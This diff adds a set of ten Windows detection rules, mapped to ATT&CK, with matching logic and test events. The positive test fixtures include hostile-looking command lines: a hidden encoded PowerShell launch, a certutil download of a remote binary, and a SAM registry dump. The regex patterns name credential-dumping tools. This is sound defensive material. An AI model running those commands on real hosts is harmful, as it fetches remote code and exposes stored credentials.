@@ -1,0 +1,539 @@
+[
+ {
+  "id": "FAL-WIN-001",
+  "title": "Windows failed-logon burst from one address",
+  "severity": "high",
+  "attack": {
+   "id": "T1110",
+   "name": "Brute Force",
+   "tactic": "Credential Access"
+  },
+  "description": "Ten or more failed logons (4625) from one source within five minutes.",
+  "remediation": "Block or rate-limit the source, enable account lockout, and check for a following successful logon (4624).",
+  "match": {
+   "field": "eventid",
+   "op": "eq",
+   "value": "4625"
+  },
+  "threshold": {
+   "count": 10,
+   "window_s": 300,
+   "group_by": [
+    "src_ip"
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4625,
+     "ip": "203.0.113.9",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 10,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4625,
+     "ip": "203.0.113.9",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 3,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-002",
+  "title": "Windows event log cleared",
+  "severity": "high",
+  "attack": {
+   "id": "T1070.001",
+   "name": "Clear Windows Event Logs",
+   "tactic": "Defense Evasion"
+  },
+  "description": "Event 1102 (Security) or 104 (System) shows a log was cleared.",
+  "remediation": "Treat as likely anti-forensics: identify the account, isolate the host if unexplained, and preserve other evidence.",
+  "match": {
+   "field": "eventid",
+   "op": "in",
+   "value": [
+    "1102",
+    "104"
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 1102,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4624,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-003",
+  "title": "Local or domain user account created",
+  "severity": "medium",
+  "attack": {
+   "id": "T1136.001",
+   "name": "Create Account: Local Account",
+   "tactic": "Persistence"
+  },
+  "description": "Event 4720: a user account was created.",
+  "remediation": "Verify against a change request; disable the account if unauthorized.",
+  "match": {
+   "field": "eventid",
+   "op": "eq",
+   "value": "4720"
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4720,
+     "ip": "",
+     "user": "newuser",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4624,
+     "ip": "",
+     "user": "newuser",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-004",
+  "title": "Member added to an administrators group",
+  "severity": "high",
+  "attack": {
+   "id": "T1098",
+   "name": "Account Manipulation",
+   "tactic": "Persistence"
+  },
+  "description": "Events 4728/4732/4756 for Administrators, Domain Admins or Enterprise Admins.",
+  "remediation": "Confirm the change was approved; remove the member if not and review the actor's session.",
+  "match": {
+   "all": [
+    {
+     "field": "eventid",
+     "op": "in",
+     "value": [
+      "4728",
+      "4732",
+      "4756"
+     ]
+    },
+    {
+     "any": [
+      {
+       "field": "message",
+       "op": "icontains_any",
+       "value": [
+        "administrators",
+        "domain admins",
+        "enterprise admins"
+       ]
+      },
+      {
+       "field": "targetusername",
+       "op": "icontains_any",
+       "value": [
+        "administrators",
+        "domain admins",
+        "enterprise admins"
+       ]
+      }
+     ]
+    }
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4732,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "A member was added to a security-enabled local group Administrators",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4732,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "A member was added to a security-enabled local group Print Operators",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-005",
+  "title": "New Windows service installed",
+  "severity": "medium",
+  "attack": {
+   "id": "T1543.003",
+   "name": "Windows Service",
+   "tactic": "Persistence"
+  },
+  "description": "Event 7045: a service was installed on the system.",
+  "remediation": "Check the service binary path and signer; remove it if unknown.",
+  "match": {
+   "field": "eventid",
+   "op": "eq",
+   "value": "7045"
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 7045,
+     "ip": "",
+     "user": "",
+     "cmd": "",
+     "msg": "A service was installed in the system",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4624,
+     "ip": "",
+     "user": "",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-006",
+  "title": "Scheduled task created",
+  "severity": "medium",
+  "attack": {
+   "id": "T1053.005",
+   "name": "Scheduled Task",
+   "tactic": "Persistence"
+  },
+  "description": "Event 4698: a scheduled task was created.",
+  "remediation": "Review the task action and author; delete it if unauthorized.",
+  "match": {
+   "field": "eventid",
+   "op": "eq",
+   "value": "4698"
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4698,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4624,
+     "ip": "",
+     "user": "admin",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-007",
+  "title": "Suspicious PowerShell command line",
+  "severity": "high",
+  "attack": {
+   "id": "T1059.001",
+   "name": "PowerShell",
+   "tactic": "Execution"
+  },
+  "description": "Encoded, hidden-window or download-and-execute PowerShell indicators in process creation.",
+  "remediation": "Decode and review the command, identify the parent process and user, and isolate the host if malicious.",
+  "match": {
+   "all": [
+    {
+     "field": "eventid",
+     "op": "in",
+     "value": [
+      "4688",
+      "1"
+     ]
+    },
+    {
+     "field": "commandline",
+     "op": "icontains_any",
+     "value": [
+      "-encodedcommand",
+      "-enc ",
+      "frombase64string",
+      "downloadstring",
+      "-windowstyle hidden",
+      "-w hidden"
+     ]
+    }
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "bob",
+     "cmd": "powershell.exe -NoP -W Hidden -enc SQBFAFgA",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "bob",
+     "cmd": "powershell.exe Get-Process",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-008",
+  "title": "Built-in tool used to download or proxy-execute content",
+  "severity": "high",
+  "attack": {
+   "id": "T1105",
+   "name": "Ingress Tool Transfer",
+   "tactic": "Command and Control"
+  },
+  "description": "certutil, bitsadmin, mshta or regsvr32 command lines that fetch remote content.",
+  "remediation": "Retrieve and inspect the fetched file, block the destination, and review the host.",
+  "match": {
+   "all": [
+    {
+     "field": "eventid",
+     "op": "in",
+     "value": [
+      "4688",
+      "1"
+     ]
+    },
+    {
+     "field": "commandline",
+     "op": "regex",
+     "value": "(certutil(\\.exe)?\\s.*-urlcache|bitsadmin(\\.exe)?\\s.*/transfer|mshta(\\.exe)?\\s+https?://|regsvr32(\\.exe)?\\s.*/i:https?://)"
+    }
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "",
+     "cmd": "certutil.exe -urlcache -f http://example.com/a.bin a.bin",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "",
+     "cmd": "certutil.exe -hashfile a.bin SHA256",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-009",
+  "title": "OS credential-dumping tool or technique",
+  "severity": "critical",
+  "attack": {
+   "id": "T1003",
+   "name": "OS Credential Dumping",
+   "tactic": "Credential Access"
+  },
+  "description": "Command lines associated with LSASS, SAM or NTDS credential extraction.",
+  "remediation": "Isolate the host, assume credentials on it are exposed and reset them (including service and admin accounts).",
+  "match": {
+   "all": [
+    {
+     "field": "eventid",
+     "op": "in",
+     "value": [
+      "4688",
+      "1"
+     ]
+    },
+    {
+     "field": "commandline",
+     "op": "regex",
+     "value": "(sekurlsa|lsadump::|procdump.*lsass|ntdsutil.*ntds|reg(\\.exe)?\\s+save\\s+hklm\\\\(sam|security|system))"
+    }
+   ]
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "",
+     "cmd": "reg.exe save HKLM\\SAM C:\\temp\\sam.save",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4688,
+     "ip": "",
+     "user": "",
+     "cmd": "reg.exe query HKLM\\Software",
+     "msg": "",
+     "repeat": 1,
+     "t": 0
+    }
+   ]
+  }
+ },
+ {
+  "id": "FAL-WIN-010",
+  "title": "Windows logon succeeded after repeated failures from the same address",
+  "severity": "critical",
+  "attack": {
+   "id": "T1078",
+   "name": "Valid Accounts",
+   "tactic": "Initial Access"
+  },
+  "description": "Five or more failed logons (4625) then a successful logon (4624) from the same IP within ten minutes.",
+  "remediation": "Treat the account as compromised: reset credentials, end sessions, and review activity after the logon.",
+  "sequence": {
+   "group_by": [
+    "src_ip"
+   ],
+   "window_s": 600,
+   "first": {
+    "count": 5,
+    "match": {
+     "field": "eventid",
+     "op": "eq",
+     "value": "4625"
+    }
+   },
+   "then": {
+    "match": {
+     "field": "eventid",
+     "op": "eq",
+     "value": "4624"
+    }
+   }
+  },
+  "tests": {
+   "format": "windows",
+   "positive": [
+    {
+     "eid": 4625,
+     "ip": "203.0.113.9",
+     "user": "bob",
+     "cmd": "",
+     "msg": "",
+     "repeat": 5,
+     "t": 0
+    },
+    {
+     "eid": 4624,
+     "ip": "203.0.113.9",
+     "user": "bob",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 30
+    }
+   ],
+   "negative": [
+    {
+     "eid": 4625,
+     "ip": "203.0.113.9",
+     "user": "bob",
+     "cmd": "",
+     "msg": "",
+     "repeat": 2,
+     "t": 0
+    },
+    {
+     "eid": 4624,
+     "ip": "203.0.113.9",
+     "user": "bob",
+     "cmd": "",
+     "msg": "",
+     "repeat": 1,
+     "t": 30
+    }
+   ]
+  }
+ }
+]
